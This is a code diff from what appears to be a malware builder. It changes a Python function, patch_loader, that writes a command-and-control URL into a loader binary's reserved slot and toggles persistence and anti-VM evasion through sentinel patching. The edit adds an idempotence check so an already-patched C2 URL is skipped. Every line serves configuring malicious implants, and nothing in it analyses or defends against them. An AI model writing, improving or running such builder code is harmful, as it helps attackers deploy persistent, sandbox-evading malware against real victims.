@@ -46,20 +46,30 @@ def patch_loader(loader_bytes, c2_url, persist=False, no_anti_vm=False):
 
     if c2_url:
         url_bytes = c2_url.encode("utf-8")
-        offset = _c2_slot(loader_bytes) if len(url_bytes) <= 255 else None
         if len(url_bytes) > 255:
             status["c2"] = "failed"
             status["errors"].append("C2 patch failed: URL exceeds 255 UTF-8 bytes")
-        elif offset is None:
-            status["c2"] = "failed"
-            status["errors"].append(
-                "C2 patch failed: expected exactly one writable, unpatched 256-byte slot")
         else:
             padded = url_bytes + b"\0" * (256 - len(url_bytes))
-            loader_bytes = (loader_bytes[:offset] + padded +
-                            loader_bytes[offset + 256:])
-            status["c2"] = "patched"
-
+            # Idempotence: if the slot is already patched with this exact URL,
+            # treat it as a no-op instead of failing or corrupting the constant.
+            already = False
+            pos = loader_bytes.find(padded)
+            if (pos != -1 and pe.section_of(loader_bytes, pos) != ".text" and
+                    pos + 256 <= len(loader_bytes)):
+                already = True
+            if already:
+                status["c2"] = "skipped"
+            else:
+                offset = _c2_slot(loader_bytes)
+                if offset is None:
+                    status["c2"] = "failed"
+                    status["errors"].append(
+                        "C2 patch failed: expected exactly one writable, unpatched 256-byte slot")
+                else:
+                    loader_bytes = (loader_bytes[:offset] + padded +
+                                    loader_bytes[offset + 256:])
+                    status["c2"] = "patched"
     for requested, key, sentinel, replacement, label in (
             (persist, "persist", PERSIST_SENTINEL, PERSIST_ENABLE, "persistence"),
             (no_anti_vm, "anti_vm", AV_SENTINEL, AV_DISABLE, "anti-VM disable")):
